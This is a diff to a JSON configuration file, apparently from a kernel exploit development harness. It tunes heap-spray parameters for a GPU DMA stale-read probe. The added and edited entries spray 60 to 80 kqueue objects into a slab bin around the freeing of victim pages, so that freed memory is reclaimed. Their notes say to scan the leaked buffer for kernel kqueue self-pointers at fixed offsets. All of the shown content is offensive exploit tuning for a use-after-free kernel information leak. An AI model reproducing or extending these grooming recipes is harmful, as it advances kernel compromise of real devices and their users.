@@ -1,5 +1,20 @@
 [
  {
+  "name": "gpu_kq_leak_pre",
+  "probe": "gpu_stale_read",
+  "spec": {
+   "mode": "full",
+   "warmup": true,
+   "pipe_spray": 0,
+   "kq_pre_spray": 60,
+   "kq_spray": 60,
+   "set_nofile": true,
+   "nofile": 1024,
+   "refresh_check": false
+  },
+  "note": "pre-fill the 320 bin with 60 kqueues before freeing the victim pages, then 60 more after: the post-free slabs must come from fresh pages. Scan DST for kqueue self-pointers at +0x88/+0xe8"
+ },
+ {
   "name": "gpu_kq_leak",
   "probe": "gpu_stale_read",
   "spec": {
@@ -11,7 +26,7 @@
    "nofile": 1024,
    "refresh_check": false
   },
-  "note": "warm-up DMA, COW/free, setrlimit(NOFILE,1024) then 80 kqueue sprays, second DMA; scan DST for kqueue self-pointers at +0x88/+0xe8. PAT = no reclaim; kq data = reclaim"
+  "note": "single-wave 80 kqueue spray (no reclaim observed 2026-12-17)"
  },
  {
   "name": "gpu_kq_leak_pipe",
